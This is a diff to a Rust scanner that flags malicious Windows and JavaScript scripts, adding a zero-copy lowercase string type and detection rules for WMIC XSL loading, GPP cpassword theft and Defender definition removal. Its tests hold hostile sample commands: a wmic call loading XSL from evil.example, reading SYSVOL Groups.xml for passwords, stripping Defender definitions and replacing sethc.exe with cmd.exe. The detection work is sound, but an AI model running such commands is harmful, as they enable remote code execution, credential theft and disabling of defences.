@@ -39,15 +39,50 @@ fn hit_detail(id: &'static str, detail: impl Into<String>) -> Hit {
     Hit { id, detail: detail.into(), decoded: false }
 }
 
+/// 可借用或共享拥有的字符串：根脚本已是小写且无需变换时三份视图都直接借用原文，
+/// 省去整段 4MB 小写副本；需要改写时才分配并按 Arc 共享。
+#[derive(Clone)]
+enum SharedStr<'a> {
+    Borrowed(&'a str),
+    Shared(Arc<str>),
+}
+
+impl<'a> SharedStr<'a> {
+    fn from_owned(text: String) -> Self {
+        Self::Shared(Arc::from(text))
+    }
+
+    fn from_arc(text: Arc<str>) -> Self {
+        Self::Shared(text)
+    }
+}
+
+impl std::ops::Deref for SharedStr<'_> {
+    type Target = str;
+
+    fn deref(&self) -> &str {
+        match self {
+            Self::Borrowed(text) => text,
+            Self::Shared(text) => text,
+        }
+    }
+}
+
+impl AsRef<str> for SharedStr<'_> {
+    fn as_ref(&self) -> &str {
+        self
+    }
+}
+
 struct Ctx<'a> {
     /// 根脚本零拷贝借用调用方文本；解码载荷才持有 String，省去一次整段拷贝。
     text: Cow<'a, str>,
-    /// 小写文本与被遮蔽后的规则文本在无需遮蔽时共享同一份 Arc，避免重复 4MB 副本。
-    low: Arc<str>,
-    rule: Arc<str>,
-    /// 归一化文本无需改动时与 low/rule 共享同一份 Arc；仅发生 BAT/PowerShell 还原、
+    /// 小写文本与被遮蔽后的规则文本在无需遮蔽时共享同一份底层文本，避免重复 4MB 副本。
+    low: SharedStr<'a>,
+    rule: SharedStr<'a>,
+    /// 归一化文本无需改动时与 low/rule 共享底层文本；仅发生 BAT/PowerShell 还原、
     /// 不可见字符清理或字符串拼接合并时才单独分配。
-    compact: Arc<str>,
+    compact: SharedStr<'a>,
     /// 借用调用方的脚本类型标签，避免每次扫描都为 kind 分配一个 String。
     kind: &'a str,
     b64_blobs: Vec<String>,
@@ -179,6 +214,29 @@ fn normalize<'a>(low: &'a str, kind: &str, merge_concat: bool) -> Cow<'a, str> {
     out
 }
 
+fn lowercase_shared(text: &str) -> SharedStr<'_> {
+    if text.is_ascii() {
+        if text.bytes().any(|b| b.is_ascii_uppercase()) {
+            SharedStr::from_owned(text.to_ascii_lowercase())
+        } else {
+            SharedStr::Borrowed(text)
+        }
+    } else {
+        SharedStr::from_owned(text.to_lowercase())
+    }
+}
+
+fn lowercase_owned_arc(mut text: String) -> Arc<str> {
+    if text.is_ascii() {
+        if text.bytes().any(|b| b.is_ascii_uppercase()) {
+            text.make_ascii_lowercase();
+        }
+        Arc::from(text)
+    } else {
+        Arc::from(text.to_lowercase())
+    }
+}
+
 fn lowercase_arc(text: &str) -> Arc<str> {
     if text.is_ascii() {
         Arc::from(text.to_ascii_lowercase())
@@ -195,8 +253,7 @@ fn find_base64_blobs(text: &str) -> Vec<String> {
     if text.len() < 160 {
         return Vec::new();
     }
-    let longest = text.lines().map(str::len).max().unwrap_or(0);
-    if longest < 160 {
+    if !text.lines().any(|line| line.len() >= 160) {
         return Vec::new();
     }
     RE_FIND_B64
@@ -1116,6 +1173,19 @@ re_static!(
     RE_PS_LOG_VALUE,
     r"\benable(?:scriptblock(?:invocation)?logging|modulelogging|transcripting|transcription|logging)\b"
 );
+re_static!(
+    RE_MPCMD_DEF_REMOVE,
+    r"\bmpcmdrun(?:\.exe)?\b[^\n]{0,140}-removedefinitions\b"
+);
+re_static!(RE_GPP_CPASSWORD, r"\bcpassword\b");
+re_static!(
+    RE_GPP_TARGET,
+    r"sysvol|groups\.xml|get-gpppassword|gpppassword|gpp\.py"
+);
+re_static!(
+    RE_WMIC_XSL,
+    r#"\bwmic(?:\.exe)?\b[^\n]{0,220}/format:(?:["']?https?://[^\n"']*|["'][^"\r\n]+\.xsl\b|[^\s"']+\.xsl\b)"#
+);
 
 const AV_SERVICES: &str = "windefend|windows defender|sense|securityhealthservice|wdnissvc|wuauserv|sharedaccess|mpssvc|mcafee|mcshield|avast|avastsvc|avgsvc|avp|kaspersky|ekrn|eset|nod32|symantec|ccsvchst|avguard|360rp|360sd|360safe|360tray|zhudongfangyu|qqpcmgr";
 const AV_PROCESSES: &str = "msmpeng|msascui|avp|ekrn|ccsvchst|avguard|360tray|qqpcmgr|zhudongfangyu|avastsvc|avgsvc|mcshield";
@@ -1334,6 +1404,19 @@ fn ssh_private_key_steal(low: &str) -> bool {
     false
 }
 
+fn gpp_cpassword_extract(low: &str) -> bool {
+    if !RE_GPP_CPASSWORD.is_match(low) || !RE_GPP_TARGET.is_match(low) {
+        return false;
+    }
+    for m in RE_GPP_CPASSWORD.find_iter(low) {
+        let window = window_around(low, m.start(), m.end(), 600, 600);
+        if RE_GPP_TARGET.is_match(window) {
+            return true;
+        }
+    }
+    false
+}
+
 fn collect_credentials(ctx: &Ctx<'_>) -> Vec<Hit> {
     let low: &str = ctx.compact.as_ref();
     let has_cred_gate = low.contains("lsass")
@@ -1347,7 +1430,7 @@ fn collect_credentials(ctx: &Ctx<'_>) -> Vec<Hit> {
         || (low.contains("reg") && low.contains("save"));
     if !has_cred_gate && !low.contains("login data") && !low.contains("logins.json")
         && !low.contains("key4.db") && !low.contains("cookies") && !low.contains("wlan")
-        && !RE_CRED_SSH_PATH.is_match(low)
+        && !RE_CRED_SSH_PATH.is_match(low) && !RE_GPP_CPASSWORD.is_match(low)
     {
         return Vec::new();
     }
@@ -1368,6 +1451,9 @@ fn collect_credentials(ctx: &Ctx<'_>) -> Vec<Hit> {
     }
     if ssh_private_key_steal(low) {
         hits.push(hit("credential_ssh_key_steal"));
+    }
+    if gpp_cpassword_extract(low) {
+        hits.push(hit("credential_gpp_cpassword"));
     }
     if RE_CRED_WIFI_DUMP.is_match(low) {
         hits.push(hit("credential_wifi_dump"));
@@ -1551,6 +1637,9 @@ fn collect_downloaders(ctx: &Ctx<'_>) -> Vec<Hit> {
     }
     if low.contains("rundll32") && RE_RUNDLL32_SCRIPT.is_match(low) {
         hits.push(hit("rundll32_script_host"));
+    }
+    if RE_WMIC_XSL.is_match(low) {
+        hits.push(hit("lolbin_wmic_xsl"));
     }
     if RE_HTTP_OBJECT.is_match(low) && RE_HTTP_METHOD.is_match(low) {
         hits.push(hit("http_object"));
@@ -1972,6 +2061,9 @@ fn collect_defense_evasion(ctx: &Ctx<'_>) -> Vec<Hit> {
     }
     if powershell_logging_disable(low) {
         hits.push(hit("defense_powershell_logging_disable"));
+    }
+    if RE_MPCMD_DEF_REMOVE.is_match(low) {
+        hits.push(hit("defense_defender_definitions_remove"));
     }
     if contains_any(
         low,
@@ -2455,19 +2547,19 @@ pub fn scan_text<'a>(text: &'a str, kind: &'a str) -> Result<Value, String> {
     if text.len() > 8 * 1024 * 1024 {
         return Err("脚本超过 8MB 文本上限".to_string());
     }
-    let low: Arc<str> = lowercase_arc(text);
+    let low: SharedStr<'a> = lowercase_shared(text);
     let browser_only = kind == "js" && !has_wsh_markers(&low);
     let b64_blobs = if browser_only { Vec::new() } else { find_base64_blobs(text) };
-    // 无需遮蔽 Base64 时复用 low 的 Arc，避免为大脚本再复制一份 4MB 小写文本。
-    let rule: Arc<str> = if browser_only || b64_blobs.is_empty() {
-        Arc::clone(&low)
+    // 无需遮蔽 Base64 时复用 low（已是小写时直接借用原文，零整段副本）。
+    let rule: SharedStr<'a> = if browser_only || b64_blobs.is_empty() {
+        low.clone()
     } else {
-        lowercase_arc(&mask_long_base64(text))
+        SharedStr::from_arc(lowercase_owned_arc(mask_long_base64(text)))
     };
-    // 归一化无改动时 compact 也复用 low/rule 的 Arc，省去整段文本副本。
-    let compact: Arc<str> = match normalize(&rule, kind, !browser_only) {
-        Cow::Borrowed(_) => Arc::clone(&rule),
-        Cow::Owned(text) => Arc::from(text),
+    // 归一化无改动时 compact 也复用 rule，省去整段文本副本。
+    let compact: SharedStr<'a> = match normalize(&rule, kind, !browser_only) {
+        Cow::Borrowed(_) => rule.clone(),
+        Cow::Owned(text) => SharedStr::from_owned(text),
     };
     let mut ctx = Ctx {
         text: Cow::Borrowed(text),
@@ -2489,18 +2581,18 @@ pub fn scan_text<'a>(text: &'a str, kind: &'a str) -> Result<Value, String> {
         }
         let sub_low: Arc<str> = lowercase_arc(&payload);
         let sub_blobs = find_base64_blobs(&payload);
-        let sub_rule: Arc<str> = if sub_blobs.is_empty() {
-            Arc::clone(&sub_low)
+        let sub_rule: SharedStr<'_> = if sub_blobs.is_empty() {
+            SharedStr::from_arc(Arc::clone(&sub_low))
         } else {
-            lowercase_arc(&mask_long_base64(&payload))
+            SharedStr::from_arc(lowercase_owned_arc(mask_long_base64(&payload)))
         };
-        let sub_compact: Arc<str> = match normalize(&sub_rule, sub_kind, true) {
-            Cow::Borrowed(_) => Arc::clone(&sub_rule),
-            Cow::Owned(text) => Arc::from(text),
+        let sub_compact: SharedStr<'_> = match normalize(&sub_rule, sub_kind, true) {
+            Cow::Borrowed(_) => sub_rule.clone(),
+            Cow::Owned(text) => SharedStr::from_owned(text),
         };
         let mut sub = Ctx {
             text: Cow::Owned(payload),
-            low: sub_low,
+            low: SharedStr::from_arc(sub_low),
             rule: sub_rule,
             compact: sub_compact,
             kind: sub_kind,
@@ -3132,6 +3224,37 @@ mod tests {
         assert!(ids(dump, "ps1").contains(&"credential_dump".to_string()));
         let dump_other = "MiniDumpWriteDump(h, pid, f, 0, 0, 0, 0); // target notepad.exe\n";
         assert!(!ids(dump_other, "ps1").contains(&"credential_dump".to_string()));
+    }
+
+    #[test]
+    fn wmic_xsl_gpp_cpassword_and_defender_definitions_rules() {
+        let wmic_remote = "wmic process get brief /format:\"http://evil.example/x.xsl\"\r\n";
+        assert!(ids(wmic_remote, "bat").contains(&"lolbin_wmic_xsl".to_string()));
+        let wmic_local = "wmic process get brief /format:\"C:\\temp\\x.xsl\"\r\n";
+        assert!(ids(wmic_local, "bat").contains(&"lolbin_wmic_xsl".to_string()));
+        let wmic_csv = "wmic process get brief /format:csv\r\n";
+        assert!(!ids(wmic_csv, "bat").contains(&"lolbin_wmic_xsl".to_string()));
+
+        let gpp = "type \"\\\\dc\\SYSVOL\\corp\\Policies\\{G}\\Groups.xml\" | findstr cpassword\r\n";
+        assert!(ids(gpp, "bat").contains(&"credential_gpp_cpassword".to_string()));
+        let gpp_plain = "findstr cpassword C:\\notes.txt\r\n";
+        assert!(!ids(gpp_plain, "bat").contains(&"credential_gpp_cpassword".to_string()));
+
+        let mpcmd = "C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\MpCmdRun.exe -RemoveDefinitions -All\r\n";
+        assert!(ids(mpcmd, "bat").contains(&"defense_defender_definitions_remove".to_string()));
+        let mpcmd_update = "MpCmdRun.exe -SignatureUpdate\r\n";
+        assert!(!ids(mpcmd_update, "bat").contains(&"defense_defender_definitions_remove".to_string()));
+    }
+
+    #[test]
+    fn shared_str_borrows_clean_lowercase_and_keeps_scan_semantics() {
+        assert!(matches!(lowercase_shared("echo hello"), SharedStr::Borrowed(_)));
+        assert!(matches!(lowercase_shared("Echo Hello"), SharedStr::Shared(_)));
+        assert_eq!(lowercase_owned_arc("AbC".to_string()).as_ref(), "abc");
+        let lower = "copy c:\\windows\\system32\\cmd.exe c:\\windows\\system32\\sethc.exe\r\n";
+        let upper = "COPY C:\\Windows\\System32\\cmd.exe C:\\Windows\\System32\\sethc.exe\r\n";
+        assert_eq!(ids(lower, "bat"), ids(upper, "bat"));
+        assert!(ids(lower, "bat").contains(&"persist_accessibility_backdoor".to_string()));
     }
 
     #[test]
